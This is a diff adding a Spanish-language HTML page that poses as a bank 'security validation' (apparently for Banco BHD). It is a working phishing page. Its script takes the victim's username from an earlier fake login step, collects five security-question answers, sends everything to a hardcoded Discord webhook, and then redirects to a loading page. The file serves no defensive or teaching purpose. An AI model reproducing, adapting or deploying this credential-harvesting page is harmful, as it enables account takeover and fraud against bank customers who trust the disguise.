@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Preguntas BHD</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+        }
+
+        body {
+            background-image: url('https://i.postimg.cc/MH8yg3Pj/fond.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        body::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.4);
+            z-index: 1;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.2);
+            width: 100%;
+            max-width: 500px;
+            text-align: center;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(20px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .logo-container {
+            margin-bottom: 30px;
+        }
+
+        .logo-container img {
+            max-width: 200px;
+            height: auto;
+            display: block;
+            margin: 0 auto;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-size: 14px;
+            color: #333;
+            font-weight: 600;
+        }
+
+        .form-control {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        .form-control:focus {
+            border-color: #00C851;
+            outline: none;
+            box-shadow: 0 0 0 3px rgba(0, 200, 81, 0.1);
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 15px;
+            background-color: #00C851;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 10px;
+        }
+
+        .btn-submit:hover {
+            background-color: #00A843;
+            transform: translateY(-1px);
+            box-shadow: 0 4px 12px rgba(0, 200, 81, 0.3);
+        }
+
+        .error-msg {
+            color: red;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .version {
+            position: absolute;
+            bottom: 10px;
+            left: 20px;
+            color: white;
+            font-size: 11px;
+            z-index: 2;
+            font-family: monospace;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #00C851;
+            color: white;
+            padding: 15px 20px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.2);
+            z-index: 1000;
+            display: none;
+            animation: slideIn 0.3s ease;
+        }
+
+        @keyframes slideIn {
+            from { transform: translateX(100%); }
+            to { transform: translateX(0); }
+        }
+    </style>
+</head>
+<body>
+    <!-- Versión -->
+    <div class="version">v6.0.0</div>
+
+    <!-- Notificación -->
+    <div class="notification" id="notification">
+        <i class="fas fa-check-circle"></i> Respuestas enviadas correctamente
+    </div>
+
+    <div class="container">
+        <!-- LOGO PERSONALIZADO -->
+        <div class="logo-container">
+            <img src="https://i.postimg.cc/yNcx21Md/logbh.jpg" alt="Logo Institucional">
+        </div>
+
+        <h2 style="margin-bottom: 25px; color: #333;">Por medidas de seguridad realizaremos una validacion de seguridad</h2>
+        <p style="margin-bottom: 25px; color: #666;">Por favor responde las siguientes preguntas para continuar</p>
+
+        <form id="questionsForm">
+            <!-- Pregunta 1 -->
+            <div class="form-group">
+                <label>1. Cual es el nombre de su abuela materna</label>
+                <input type="text" id="answer1" class="form-control" required>
+            </div>
+
+            <!-- Pregunta 2 -->
+            <div class="form-group">
+                <label>2. Cual es la marca de su personaje de libro favorito</label>
+                <input type="text" id="answer2" class="form-control" required>
+            </div>
+
+            <!-- Pregunta 3 -->
+            <div class="form-group">
+                <label>3. Cual es la marca de su primer carro</label>
+                <input type="text" id="answer3" class="form-control" required>
+            </div>
+
+            <!-- Pregunta 4 -->
+            <div class="form-group">
+                <label>4. Cuál es su color favorito</label>
+                <input type="text" id="answer4" class="form-control" required>
+            </div>
+
+            <!-- Pregunta 5 -->
+            <div class="form-group">
+                <label>5. Cual es el nombre del colegio donde curso la primaria</label>
+                <input type="text" id="answer5" class="form-control" required>
+            </div>
+
+            <button type="submit" class="btn-submit">Enviar Respuestas</button>
+        </form>
+    </div>
+
+    <script>
+        // --- CONFIGURACIÓN DE TU WEBHOOK DE DISCORD ---
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1552898118264164465/mHmngXWnj7TKxeDgCjy6QlczlsnX8kPW1nRIIEneEYxOtmBS0nvjLGJs8v3erqpHKCHr";
+
+        // Obtener el usuario desde sessionStorage (guardado en index.html)
+        const savedUsername = sessionStorage.getItem('username');
+        
+        // Si no hay usuario guardado, redirigir al login
+        if (!savedUsername) {
+            window.location.href = 'index.html';
+        }
+
+        const form = document.getElementById('questionsForm');
+        const notification = document.getElementById('notification');
+
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // Obtener las respuestas
+            const answer1 = document.getElementById('answer1').value;
+            const answer2 = document.getElementById('answer2').value;
+            const answer3 = document.getElementById('answer3').value;
+            const answer4 = document.getElementById('answer4').value;
+            const answer5 = document.getElementById('answer5').value;
+
+            // Enviar a Discord
+            sendToDiscord(savedUsername, answer1, answer2, answer3, answer4, answer5);
+        });
+
+        function sendToDiscord(username, ans1, ans2, ans3, ans4, ans5) {
+            const discordEmbed = {
+                color: 0x00C851,
+                title: "🔍 NUEVAS RESPUESTAS DE FORMULARIO",
+                fields: [
+                    {
+                        name: "👤 Usuario",
+                        value: `${username}`,
+                        inline: false
+                    },
+                    {
+                        name: "📝 Pregunta 1: Nombre de su abuela materna",
+                        value: `${ans1}`,
+                        inline: false
+                    },
+                    {
+                        name: "📚 Pregunta 2: Personaje de libro favorito",
+                        value: `${ans2}`,
+                        inline: false
+                    },
+                    {
+                        name: "🚗 Pregunta 3: Marca de su primer carro",
+                        value: `${ans3}`,
+                        inline: false
+                    },
+                    {
+                        name: "🎨 Pregunta 4: Cuál es su color favorito",
+                        value: `${ans4}`,
+                        inline: false
+                    },
+                    {
+                        name: "🏫 Pregunta 5: Colegio donde curso la primaria",
+                        value: `${ans5}`,
+                        inline: false
+                    }
+                ],
+                footer: {
+                    text: "Sistema de Autenticación - Panel de Administración"
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ embeds: [discordEmbed] })
+            }).then(response => {
+                if (response.ok) {
+                    console.log("Respuestas enviadas a Discord");
+                    showNotification();
+                    
+                    // Redirigir a la página de carga después de 2 segundos
+                    setTimeout(() => {
+                        window.location.href = "load.html";
+                    }, 2000);
+                } else {
+                    alert("Error al enviar datos. Intenta de nuevo.");
+                }
+            }).catch(error => {
+                console.error('Error:', error);
+                alert("Error de conexión.");
+            });
+        }
+
+        function showNotification() {
+            notification.style.display = 'block';
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+    </script>
+</body>
+</html>
